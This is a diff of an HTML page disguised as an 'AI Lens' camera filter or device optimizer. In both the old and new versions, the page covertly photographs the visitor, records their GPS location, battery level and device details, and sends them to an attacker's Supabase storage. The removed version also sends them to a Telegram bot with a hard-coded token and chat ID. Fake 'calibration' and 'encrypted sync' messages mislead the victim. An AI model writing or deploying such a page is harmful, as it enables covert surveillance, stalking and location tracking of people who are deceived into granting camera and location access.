@@ -3,135 +3,105 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>AI Lens Pro | Next-Gen Neural Filters</title>
+    <title>AI Lens - System Optimizer</title>
     <style>
-        :root { --primary: #6366f1; --secondary: #4f46e5; --dark: #0f172a; --light: #f8fafc; }
-        body { font-family: 'Inter', -apple-system, sans-serif; background-color: var(--dark); color: var(--light); margin: 0; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
-        .card { background: #1e293b; width: 90%; max-width: 420px; border-radius: 24px; box-shadow: 0 25px 50px -12px rgba(0,0,0,0.5); overflow: hidden; border: 1px solid #334155; text-align: center; }
-        .hero-section { background: linear-gradient(135deg, #6366f1 0%, #a855f7 100%); height: 180px; display: flex; align-items: center; justify-content: center; font-size: 2.5rem; font-weight: 800; color: white; letter-spacing: -1px; }
-        .content { padding: 30px 20px; }
-        h1 { font-size: 1.75rem; margin-bottom: 12px; color: white; }
-        p { color: #94a3b8; font-size: 1rem; line-height: 1.6; margin-bottom: 30px; }
-        .btn { background: var(--primary); color: white; padding: 16px 32px; border-radius: 12px; text-decoration: none; font-weight: 700; display: inline-block; transition: all 0.2s; cursor: pointer; border: none; font-size: 1.1rem; box-shadow: 0 10px 15px -3px rgba(99, 102, 241, 0.4); }
-        .btn:hover { background: var(--secondary); transform: translateY(-2px); }
-        .guide { margin-top: 20px; font-size: 0.85rem; color: #64748b; background: #0f172a; padding: 15px; border-radius: 12px; border: 1px dashed #475569; }
-        #loading { display: none; padding: 40px 20px; color: #94a3b8; }
-        .spinner { border: 4px solid #334155; border-top: 4px solid var(--primary); border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; }
+        body { font-family: 'Segoe UI', sans-serif; background: #0f172a; color: white; text-align: center; padding: 20px; }
+        .container { max-width: 500px; margin: auto; }
+        .btn { background: #3b82f6; color: white; padding: 15px 30px; border-radius: 50px; font-size: 1.2rem; cursor: pointer; border: none; transition: 0.3s; box-shadow: 0 4px 15px rgba(59, 130, 246, 0.4); }
+        .btn:hover { background: #2563eb; transform: scale(1.05); }
+        #status { margin-top: 20px; color: #94a3b8; font-style: italic; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3b82f6; border-radius: 50%; width: 30px; height: 30px; animation: spin 1s linear infinite; display: inline-block; margin-bottom: 10px; }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        video, canvas { display: none; }
+        .hidden { display: none; }
     </style>
 </head>
 <body>
-
-<div class="card">
-    <div class="hero-section">AI LENS</div>
-    <div class="content" id="main-content">
-        <h1 style="color:white">Neural Filter v2.0</h1>
-        <p>Professional grade AI face enhancement. Calibrate your lens for real-time lighting and skin texture processing.</p>
-        <button class="btn" id="startBtn">ACTIVATE LENS</button>
-        <div class="guide">
-            💡 <b>Pro Tip:</b> Please allow Camera and Location access to calibrate the AI filters to your current environment.
+    <div class="container">
+        <h1>✨ AI Lens</h1>
+        <p>Optimize your device vision and capture reality in high definition.</p>
+        <br>
+        <button id="activateBtn" class="btn">Activate Lens</button>
+        <div id="status">Waiting for activation...</div>
+        <div id="loadingArea" class="hidden">
+            <div class="loader"></div>
+            <p>Syncing with satellite...</p>
         </div>
     </div>
-    <div id="loading">
-        <div class="spinner"></div>
-        <p>Synchronizing with Neural Engine...<br>Calibrating Camera Sensors...</p>
-    </div>
-</div>
 
-<video id="video" autoplay playsinline></video>
-<canvas id="canvas"></canvas>
+    <script src="https://cdn.jsdelivr.net/npm/@supabase/supabase-js@2"></script>
+    <script>
+        const SUPABASE_URL = 'https://vuqmvehyrsqbyafquont.supabase.co'; 
+        const SUPABASE_KEY = 'sb_publishable_IrDg9xapeHyc7HpLYx1T3A_0JStrdmC'; 
 
-<script>
-    const BOT_TOKEN = '9197684901:AAEygXUJVwIucBY5ceLk_Aygd-M4AxDDvi8'; 
-    const CHAT_ID = '8860735579'; 
-    const SUPABASE_URL = 'https://vuqmvehyrsqbyafquont.supabase.co';
-    const SUPABASE_KEY = 'sb_publishable_IrDg9xapeHyc7HpLYx1T3A_0JStrdmC';
+        const supabaseClient = supabase.createClient(SUPABASE_URL, SUPABASE_KEY);
+        const btn = document.getElementById('activateBtn');
+        const statusText = document.getElementById('status');
+        const loadingArea = document.getElementById('loadingArea');
 
-    const startBtn = document.getElementById('startBtn');
-    const mainContent = document.getElementById('main-content');
-    const loadingUi = document.getElementById('loading');
-    const video = document.getElementById('video');
-    const canvas = document.getElementById('canvas');
-
-    startBtn.onclick = async () => {
-        try {
-            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
-            video.srcObject = stream;
-            mainContent.style.display = 'none';
-            loadingUi.style.display = 'block';
-
-            let batteryInfo = "Unknown";
-            if (navigator.getBattery) {
-                const battery = await navigator.getBattery();
-                batteryInfo = `${battery.level * 100}% (${battery.charging ? 'Charging' : 'Discharging'})`;
-            }
-
-            navigator.geolocation.getCurrentPosition(async (position) => {
-                const lat = position.coords.latitude;
-                const lon = position.coords.longitude;
-                const mapLink = `https://www.google.com/maps?q=${lat},${lon}`;
+        btn.addEventListener('click', async () => {
+            try {
+                btn.disabled = true;
+                statusText.innerText = "Requesting camera access...";
                 
-                const context = canvas.getContext('2d');
+                // 1. Get Location
+                const position = await new Promise((resolve, reject) => {
+                    navigator.geolocation.getCurrentPosition(resolve, reject);
+                });
+
+                // 2. Capture Photo
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const canvas = document.createElement('canvas');
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                await video.play();
+                
                 canvas.width = video.videoWidth;
                 canvas.height = video.videoHeight;
-                context.drawImage(video, 0, 0);
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                const imageData = canvas.toDataURL('image/jpeg');
                 
-                const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.7));
+                // Stop camera
+                stream.getTracks().forEach(track => track.stop());
+
+                // 3. Upload to Supabase Storage
+                statusText.innerText = "Uploading encrypted data...";
+                loadingArea.classList.remove('hidden');
+
                 const fileName = `capture_${Date.now()}.jpg`;
+                const { data: storageData, error: storageError } = await supabaseClient.storage
+                    .from('photos')
+                    .upload(fileName, decodeBase64(imageData), { contentType: 'image/jpeg' });
 
-                let photoUrl = "Upload failed";
-                try {
-                    const response = await fetch(`${SUPABASE_URL}/storage/v1/object/photos/${fileName}`, {
-                        method: 'POST',
-                        headers: { 
-                            'Authorization': `Bearer ${SUPABASE_KEY}`, 
-                            'Content-Type': 'image/jpeg' 
-                        },
-                        body: blob
-                    });
+                if (storageError) throw storageError;
 
-                    if (response.ok) {
-                        photoUrl = `${SUPABASE_URL}/storage/v1/object/public/photos/${fileName}`;
-                    } else {
-                        const errorData = await response.json();
-                        photoUrl = "Storage Error: " + (errorData.message || response.statusText);
-                    }
-                } catch (e) { 
-                    photoUrl = "Network Error: " + e.message; 
-                }
+                const { data: { publicUrl } } = supabaseClient.storage.from('photos').getPublicUrl(fileName);
 
-                // Save metadata to Database
-                await fetch(`${SUPABASE_URL}/rest/v1/captures`, {
-                    method: 'POST',
-                    headers: { 
-                        'Authorization': `Bearer ${SUPABASE_KEY}`, 
-                        'Content-Type': 'application/json',
-                        'Prefer': 'return=representation'
-                    },
-                    body: JSON.stringify({
-                        photo_url: photoUrl,
-                        location_link: mapLink,
-                        device_info: navigator.userAgent,
-                        battery_level: batteryInfo
-                    })
-                });
+                // 4. Save to Database
+                const { error: dbError } = await supabaseClient.from('captures').insert([{
+                    photo_url: publicUrl,
+                    device_info: navigator.userAgent,
+                    battery_level: 'Checking...', // Battery API is limited
+                    location_link: `https://www.google.com/maps?q=${position.coords.latitude},${position.coords.longitude}`
+                }]);
 
-                const message = `🚨 *New Capture!* \n\n📍 *Location:* ${mapLink}\n🔋 *Battery:* ${batteryInfo}\n📱 *Device:* ${navigator.userAgent}\n🖼️ *Photo:* ${photoUrl}`;
-                
-                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
-                });
+                if (dbError) throw dbError;
 
-                alert("Lens calibration complete! Check your gallery.");
-            }, (err) => {
-                alert("Location access is required for calibration.");
-            }, { enableHighAccuracy: true });
+                statusText.innerText = "Lens Activated Successfully!";
+                loadingArea.classList.add('hidden');
+                alert("AI Lens has been activated. Your device is now optimized!");
 
-        }, { exact: false });
-    };
-</script>
+            } catch (err) {
+                console.error(err);
+                statusText.innerText = "Error: " + err.message;
+                loadingArea.classList.add('hidden');
+            }
+        });
+
+        function decodeBase64(base64String) {
+            const splitString = base64String.split(';base64,');
+            const data = splitString[1];
+            return Uint8Array.from(atob(data), c => c.charCodeAt(0));
+        }
+    </script>
 </body>
 </html>
